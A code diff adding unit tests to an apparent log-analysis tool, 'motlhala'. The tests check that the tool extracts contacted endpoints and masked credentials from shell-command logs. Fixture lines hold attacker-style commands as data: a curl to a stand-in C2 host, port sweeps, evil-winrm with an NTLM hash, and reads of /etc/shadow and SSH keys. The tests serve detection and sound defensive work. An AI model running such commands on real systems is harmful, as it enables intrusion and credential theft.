@@ -2307,6 +2307,347 @@ class TestTraceGraphDB(unittest.TestCase):
             self.assertEqual(rpc_hosts["ambig-win"]["os_type"], "windows")
             self.assertEqual(rpc_hosts["ambig-win"]["os_source"], "manual")
 
+    def test_contacted_endpoints_conns_loops_and_exports(self) -> None:
+        import csv as _csv
+
+        env = dict(os.environ)
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_ep_scope_") as tmp:
+            db_p = os.path.join(tmp, "scope.db")
+            csv_p = os.path.join(tmp, "scope.csv")
+            with open(csv_p, "w", encoding="utf-8", newline="") as fh:
+                fh.write("ts,host,user,cmd\n")
+                fh.write('2026-12-16 18:00:00,lin01,deploy,"for h in 10.10.0.21 10.10.0.22 db01.corp.local; do ssh -p 2222 root@$h hostname; done"\n')
+                fh.write('2026-12-16 18:01:00,lin01,deploy,"for ip in 10.0.3.{1..5}; do nc -zv $ip 22; done"\n')
+                fh.write('2026-12-16 18:02:00,lin01,deploy,"for p in 22 445 3389; do timeout 1 bash -c ""echo >/dev/tcp/10.10.0.50/$p""; done"\n')
+                fh.write('2026-12-16 18:03:00,lin01,deploy,"while read h; do ssh admin@$h id; done < hosts.txt"\n')
+                fh.write('2026-12-16 18:04:00,lin01,deploy,"curl https://c2.invalid:8443/stage"\n')
+                fh.write('2026-12-16 18:05:00,win01,CORP\\sa,"sqlcmd -S 10.10.0.52\\PROD,1433 -U sa"\n')
+                fh.write('2026-12-16 18:06:00,lin01,deploy,"ping -c 1 10.10.0.99"\n')
+
+            p_ing = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", csv_p, "--db", db_p,
+                 "--ts-col", "ts", "--host-col", "host", "--user-col", "user",
+                 "--event-col", "cmd", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ing.returncode, 0, p_ing.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                eps = db.get_contacted_endpoints()
+                by_ep = {r["endpoint"]: r for r in eps}
+                # Explicit loop unpacked into 3 individual endpoint rows
+                for tgt in ("10.10.0.21", "10.10.0.22", "db01.corp.local"):
+                    self.assertIn(tgt, by_ep, by_ep.keys())
+                    self.assertEqual(by_ep[tgt]["ports"], "2222", by_ep[tgt])
+                    self.assertEqual(by_ep[tgt]["via_loop"], "yes")
+                    self.assertIn("ssh -p 2222", by_ep[tgt]["command"])
+
+                # Range loop compact by default, expands with expand_ranges=True
+                self.assertIn("10.0.3.1-5", by_ep)
+                self.assertEqual(by_ep["10.0.3.1-5"]["endpoint_type"], "ip_range")
+                self.assertEqual(by_ep["10.0.3.1-5"]["ports"], "22")
+                eps_exp = db.get_contacted_endpoints(expand_ranges=True)
+                exp_names = {r["endpoint"] for r in eps_exp}
+                for i in range(1, 6):
+                    self.assertIn(f"10.0.3.{i}", exp_names)
+
+                # Port sweep loop
+                self.assertIn("10.10.0.50", by_ep)
+                self.assertEqual(by_ep["10.10.0.50"]["ports"], "22,445,3389")
+
+                # File-fed loop has blank port and uses "in file: <filename>"
+                self.assertIn("in file: hosts.txt", by_ep, by_ep.keys())
+                self.assertEqual(by_ep["in file: hosts.txt"]["endpoint_type"], "file_list")
+                self.assertEqual(by_ep["in file: hosts.txt"]["ip_scope"], "file")
+                self.assertEqual(by_ep["in file: hosts.txt"]["ports"], "")
+
+                # Direct connections with & without port
+                self.assertEqual(by_ep["c2.invalid"]["ports"], "8443")
+                self.assertEqual(by_ep["10.10.0.52"]["ports"], "1433")
+                self.assertEqual(by_ep["10.10.0.99"]["ports"], "")
+
+                # Unique rollup deduplicates per (source_host, endpoint)
+                uniq = db.get_contacted_endpoints(unique=True)
+                u_keys = {(r["source_host"], r["endpoint"]) for r in uniq}
+                self.assertEqual(len(uniq), len(u_keys))
+                self.assertIn(("lin01", "10.10.0.21"), u_keys)
+
+                # export_extract(scope="endpoints") API
+                ep_ext_csv = os.path.join(tmp, "ext_ep.csv")
+                r_ext = db.export_extract(scope="endpoints", fmt="csv", out_path=ep_ext_csv)
+                self.assertTrue(os.path.exists(ep_ext_csv))
+                self.assertEqual(r_ext["scope"], "endpoints")
+
+            # CLI exports: CSV custom cols, JSON (omits empty ports on ping), MD, PDF, unique + expand-ranges
+            ep_csv = os.path.join(tmp, "ep.csv")
+            ep_json = os.path.join(tmp, "ep.json")
+            ep_md = os.path.join(tmp, "ep.md")
+            ep_pdf = os.path.join(tmp, "ep.pdf")
+            ep_standalone = os.path.join(tmp, "ep_standalone.csv")
+
+            for cmd in (
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-endpoints", ep_csv,
+                 "--csv-columns", "ts,source_host,endpoint,ports,command", "--expand-ranges", "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-endpoints", ep_json, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-endpoints", ep_md, "--endpoints-unique", "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-endpoints", ep_pdf, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", csv_p, "--ts-col", "ts", "--host-col", "host",
+                 "--user-col", "user", "--event-col", "cmd", "--export-endpoints", ep_standalone, "--no-progress"],
+            ):
+                p = subprocess.run(cmd, capture_output=True, text=True, env=env)
+                self.assertEqual(p.returncode, 0, p.stderr)
+
+            with open(ep_csv, "r", encoding="utf-8") as fh:
+                hdr = next(_csv.reader(fh))
+                self.assertEqual(hdr, ["ts", "source_host", "endpoint", "ports", "command"])
+            with open(ep_json, "r", encoding="utf-8") as fh:
+                jdata = json.load(fh)
+            ping_row = next(r for r in jdata["endpoints"] if r["endpoint"] == "10.10.0.99")
+            self.assertNotIn("ports", ping_row, ping_row)
+            with open(ep_md, "r", encoding="utf-8") as fh:
+                md_txt = fh.read()
+            self.assertIn("10.10.0.21", md_txt)
+            self.assertIn("Unique Endpoints", md_txt)
+            with open(ep_pdf, "rb") as fh:
+                self.assertEqual(fh.read(5), b"%PDF-")
+            self.assertTrue(os.path.exists(ep_standalone))
+
+            # RPC export_extract(scope="endpoints")
+            with subprocess.Popen(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                text=True, env=env,
+            ) as rpc_proc:
+                assert rpc_proc.stdin is not None and rpc_proc.stdout is not None
+                rpc_out = os.path.join(tmp, "rpc_ep.csv")
+                req = json.dumps({"id": 1, "method": "export_extract", "params": {"scope": "endpoints", "format": "csv", "path": rpc_out}})
+                rpc_proc.stdin.write(req + "\n")
+                rpc_proc.stdin.flush()
+                resp = json.loads(rpc_proc.stdout.readline())
+                rpc_proc.stdin.close()
+                rpc_proc.wait(timeout=5)
+            self.assertNotIn("error", resp, resp)
+            self.assertTrue(os.path.exists(rpc_out))
+
+    def test_network_enum_fields_deep_loops_and_credentials_export(self) -> None:
+        import base64 as _b64
+        import csv as _csv
+
+        raw_secrets = [
+            "S3cr3tP@ss!2026",
+            "CurlPass#99",
+            "MysqlPass!77",
+            "SmbPass$55",
+            "PgPass!42",
+            "SshPass!88",
+            "31d6cfe0d16ae931b73c59d7e0c089c0",
+            "BasicPass!11",
+            "BearerTokSuperSecret99",
+        ]
+        basic_b64 = _b64.b64encode(b"apiuser:BasicPass!11").decode("ascii")
+        raw_secrets.extend([basic_b64, "QuotedPass!9", "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"])
+
+        env = dict(os.environ)
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_net_creds_") as tmp:
+            db_p = os.path.join(tmp, "netcreds.db")
+            csv_p = os.path.join(tmp, "netcreds.csv")
+            with open(csv_p, "w", encoding="utf-8", newline="") as fh:
+                fh.write("ts,host,user,cmd\n")
+                # URI / curl with -u
+                fh.write('2026-12-17 10:00:00,lin01,ops,"curl -s -u svc_curl:CurlPass#99 https://api.corp.local:8443/v1"\n')
+                # impacket mssqlclient with '@' in password
+                fh.write("2026-12-17 10:01:00,lin01,ops,\"mssqlclient.py 'CORP/sa:S3cr3tP@ss!2026@10.10.0.52' -windows-auth\"\n")
+                # mysql -P port must NOT be mistaken for password
+                fh.write('2026-12-17 10:02:00,lin01,ops,"mysql -h 10.10.0.53 -P 3307 -u dbadmin -pMysqlPass!77"\n')
+                # smbclient -U user%pass
+                fh.write('2026-12-17 10:03:00,lin01,ops,"smbclient //10.10.0.54/C$ -U CORP\\backup%SmbPass$55"\n')
+                # evil-winrm -u -H NTLM
+                fh.write('2026-12-17 10:04:00,lin01,ops,"evil-winrm -i 10.10.0.55 -u admin -H 31d6cfe0d16ae931b73c59d7e0c089c0"\n')
+                # PGPASSWORD + psql
+                fh.write('2026-12-17 10:05:00,lin01,ops,"PGPASSWORD=PgPass!42 psql -h 10.10.0.56 -U postgres -d app"\n')
+                # sshpass -p + ssh
+                fh.write('2026-12-17 10:06:00,lin01,ops,"sshpass -p SshPass!88 ssh -p 2222 deploy@10.10.0.57 id"\n')
+                # Authorization Basic + Bearer
+                fh.write(f'2026-12-17 10:07:00,lin01,ops,"curl -H ""Authorization: Basic {basic_b64}"" https://auth.corp.local/token"\n')
+                fh.write('2026-12-17 10:08:00,lin01,ops,"curl -H ""Authorization: Bearer BearerTokSuperSecret99"" https://data.corp.local/dump"\n')
+                # Deep nested bash loop
+                fh.write('2026-12-17 10:09:00,lin01,ops,"for i in $(seq 1 3); do for j in $(seq 1 4); do curl -s http://10.10.$i.$j/; done; done"\n')
+                # Non-cat/seq command-sub loop
+                fh.write('2026-12-17 10:10:00,lin01,ops,"for h in $(dig +short corp.local); do curl -s http://$h/health; done"\n')
+                # CIDR target kept intact
+                fh.write('2026-12-17 10:11:00,lin01,ops,"nmap -sn 10.10.0.0/24"\n')
+                # File-derived loop
+                fh.write('2026-12-17 10:12:00,lin01,ops,"while read h; do ssh admin@$h uname; done < /tmp/targets_list.txt"\n')
+                # File-only credential accesses
+                fh.write('2026-12-17 10:13:00,lin01,ops,"cat /etc/shadow"\n')
+                fh.write('2026-12-17 10:14:00,lin01,ops,"cat /root/.ssh/id_rsa"\n')
+                fh.write('2026-12-17 10:15:00,lin01,ops,"grep DB /var/www/app/.env"\n')
+                # Repeat curl cred for unique rollup count check
+                fh.write('2026-12-17 10:16:00,lin01,ops,"curl -s -u svc_curl:CurlPass#99 https://api.corp.local:8443/v2"\n')
+                # Review regression cases: mysql interactive -p dbname, quoted -p'...', and AWS env key pair
+                fh.write('2026-12-17 10:17:00,lin01,ops,"mysql -h 10.10.0.58 -u root -p prod_db"\n')
+                fh.write('2026-12-17 10:18:00,lin01,ops,"mysql -h 10.10.0.59 -u root -p\'QuotedPass!9\' prod_db"\n')
+                fh.write('2026-12-17 10:19:00,lin01,ops,"AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY aws s3 ls"\n')
+
+            p_ing = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", csv_p, "--db", db_p,
+                 "--ts-col", "ts", "--host-col", "host", "--user-col", "user",
+                 "--event-col", "cmd", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ing.returncode, 0, p_ing.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                eps = db.get_contacted_endpoints()
+                by_ep = {r["endpoint"]: r for r in eps}
+
+                # Check main command extraction (just the tool name)
+                self.assertEqual(by_ep["api.corp.local"]["command_used"], "curl")
+                self.assertIn("svc_curl:", by_ep["api.corp.local"]["credentials"])
+                self.assertEqual(by_ep["10.10.0.52"]["command_used"], "mssqlclient.py")
+                self.assertIn("CORP/sa:", by_ep["10.10.0.52"]["credentials"])
+                self.assertEqual(by_ep["10.10.0.53"]["command_used"], "mysql")
+                self.assertEqual(by_ep["10.10.0.53"]["ports"], "3307")
+                self.assertIn("dbadmin:", by_ep["10.10.0.53"]["credentials"])
+                self.assertNotIn("3307", by_ep["10.10.0.53"]["credentials"])
+                self.assertEqual(by_ep["10.10.0.54"]["command_used"], "smbclient")
+                self.assertEqual(by_ep["10.10.0.55"]["command_used"], "evil-winrm")
+                self.assertIn("ntlm:", by_ep["10.10.0.55"]["credentials"])
+                self.assertEqual(by_ep["10.10.0.56"]["command_used"], "psql")
+                self.assertEqual(by_ep["10.10.0.57"]["command_used"], "ssh")
+
+                # Deep nested & cmd-sub loops use "loop: <logic>" with endpoint_type="loop_logic"
+                loop_rows = [r for r in eps if r["endpoint_type"] == "loop_logic"]
+                self.assertGreaterEqual(len(loop_rows), 2, eps)
+                self.assertTrue(all(str(r["endpoint"]).startswith("loop: ") for r in loop_rows))
+                self.assertTrue(any("for j in" in str(r["endpoint"]) for r in loop_rows), loop_rows)
+                self.assertTrue(any("dig +short" in str(r["endpoint"]) for r in loop_rows), loop_rows)
+
+                # CIDR target preserved on its own
+                self.assertIn("10.10.0.0/24", by_ep)
+                self.assertEqual(by_ep["10.10.0.0/24"]["endpoint_type"], "cidr")
+
+                # File-derived loop labelled "in file: <filename>"
+                self.assertIn("in file: targets_list.txt", by_ep)
+                self.assertEqual(by_ep["in file: targets_list.txt"]["endpoint_type"], "file_list")
+                self.assertEqual(by_ep["in file: targets_list.txt"]["ip_scope"], "file")
+
+                # Raw secrets must NOT appear in any endpoints row
+                eps_dump = json.dumps(eps)
+                for sec in raw_secrets:
+                    self.assertNotIn(sec, eps_dump, f"raw secret leaked in endpoints: {sec}")
+
+                # Credential records check + file-only rule
+                creds = db.get_credential_records()
+                by_user = {}
+                for cr in creds:
+                    by_user.setdefault(cr["username"], []).append(cr)
+                for expected_u in ("svc_curl", "CORP/sa", "dbadmin", "CORP\\backup", "admin", "postgres", "deploy", "apiuser", "Bearer"):
+                    self.assertIn(expected_u, by_user, list(by_user.keys()))
+                    self.assertTrue(by_user[expected_u][0]["obfuscated_password"], expected_u)
+
+                # File-only accesses put filename in username & leave obfuscated_password blank
+                for fname in ("shadow", "id_rsa", ".env"):
+                    self.assertIn(fname, by_user, list(by_user.keys()))
+                    self.assertEqual(by_user[fname][0]["obfuscated_password"], "")
+                    self.assertEqual(by_user[fname][0]["cred_kind"], "cred_file")
+
+                # Raw secrets must NOT appear in credentials rows either
+                creds_dump = json.dumps(creds)
+                for sec in raw_secrets:
+                    self.assertNotIn(sec, creds_dump, f"raw secret leaked in creds: {sec}")
+
+                # Unique rollup aggregates repeated svc_curl hits
+                c_uniq = db.get_credential_records(unique=True)
+                svc_u = next(r for r in c_uniq if r["username"] == "svc_curl")
+                self.assertEqual(svc_u["hit_count"], 2)
+
+                # Review regression assertions:
+                # 1. mysql -u root -p prod_db must NOT treat prod_db as a password
+                self.assertFalse(any("prod_db" in str(r["obfuscated_password"]) for r in creds), creds)
+                # 2. mysql -u root -p'QuotedPass!9' MUST extract obfuscated QuotedPass!9
+                root_rows = by_user.get("root", [])
+                self.assertEqual(len(root_rows), 1, root_rows)
+                self.assertTrue(root_rows[0]["obfuscated_password"], root_rows)
+                self.assertNotIn("QuotedPass!9", root_rows[0]["obfuscated_password"])
+                # 3. AWS_ACCESS_KEY_ID + AWS_SECRET_ACCESS_KEY emits a single row (no blank-secret dup)
+                aws_rows = by_user.get("AKIAIOSFODNN7EXAMPLE", [])
+                self.assertEqual(len(aws_rows), 1, aws_rows)
+                self.assertTrue(aws_rows[0]["obfuscated_password"], aws_rows)
+
+            # CLI exports & --list-csv-columns
+            p_cols = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--list-csv-columns"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_cols.returncode, 0, p_cols.stderr)
+            self.assertIn("credentials:", p_cols.stdout)
+            self.assertIn("credentials_unique:", p_cols.stdout)
+
+            cr_csv = os.path.join(tmp, "creds.csv")
+            cr_json = os.path.join(tmp, "creds.json")
+            cr_md = os.path.join(tmp, "creds.md")
+            cr_pdf = os.path.join(tmp, "creds.pdf")
+            cr_standalone = os.path.join(tmp, "creds_sa.csv")
+            ep_md = os.path.join(tmp, "ep_new.md")
+            ep_pdf = os.path.join(tmp, "ep_new.pdf")
+
+            for cmd in (
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-creds", cr_csv, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-creds", cr_json, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-creds", cr_md, "--creds-unique", "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-creds", cr_pdf, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", csv_p, "--ts-col", "ts", "--host-col", "host",
+                 "--user-col", "user", "--event-col", "cmd", "--export-creds", cr_standalone, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-endpoints", ep_md, "--no-progress"],
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--export-endpoints", ep_pdf, "--no-progress"],
+            ):
+                p = subprocess.run(cmd, capture_output=True, text=True, env=env)
+                self.assertEqual(p.returncode, 0, f"{cmd}: {p.stderr}")
+
+            # Verify no raw secret leaked in text exports
+            for path_check in (cr_csv, cr_json, cr_md, cr_standalone, ep_md):
+                with open(path_check, "r", encoding="utf-8") as fh:
+                    blob = fh.read()
+                for sec in raw_secrets:
+                    self.assertNotIn(sec, blob, f"raw secret leaked in {path_check}: {sec}")
+
+            with open(cr_json, "r", encoding="utf-8") as fh:
+                cj = json.load(fh)
+            shadow_j = next(r for r in cj["credentials"] if r["username"] == "shadow")
+            self.assertNotIn("obfuscated_password", shadow_j, shadow_j)
+            with open(cr_csv, "r", encoding="utf-8") as fh:
+                cr_hdr = next(_csv.reader(fh))
+            self.assertEqual(cr_hdr[:4], ["ts", "username", "obfuscated_password", "where_seen"])
+            with open(cr_pdf, "rb") as fh:
+                self.assertEqual(fh.read(5), b"%PDF-")
+            with open(ep_pdf, "rb") as fh:
+                self.assertEqual(fh.read(5), b"%PDF-")
+            with open(ep_md, "r", encoding="utf-8") as fh:
+                ep_md_txt = fh.read()
+            self.assertIn("Command Used", ep_md_txt)
+            self.assertIn("Credentials", ep_md_txt)
+
+            # RPC export_extract(scope="credentials")
+            with subprocess.Popen(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                text=True, env=env,
+            ) as rpc_proc:
+                assert rpc_proc.stdin is not None and rpc_proc.stdout is not None
+                rpc_out = os.path.join(tmp, "rpc_creds.csv")
+                req = json.dumps({"id": 1, "method": "export_extract", "params": {"scope": "credentials", "format": "csv", "path": rpc_out}})
+                rpc_proc.stdin.write(req + "\n")
+                rpc_proc.stdin.flush()
+                resp = json.loads(rpc_proc.stdout.readline())
+                rpc_proc.stdin.close()
+                rpc_proc.wait(timeout=5)
+            self.assertNotIn("error", resp, resp)
+            self.assertEqual(resp["result"]["scope"], "credentials")
+            self.assertTrue(os.path.exists(rpc_out))
+
 
 if __name__ == "__main__":
     unittest.main()
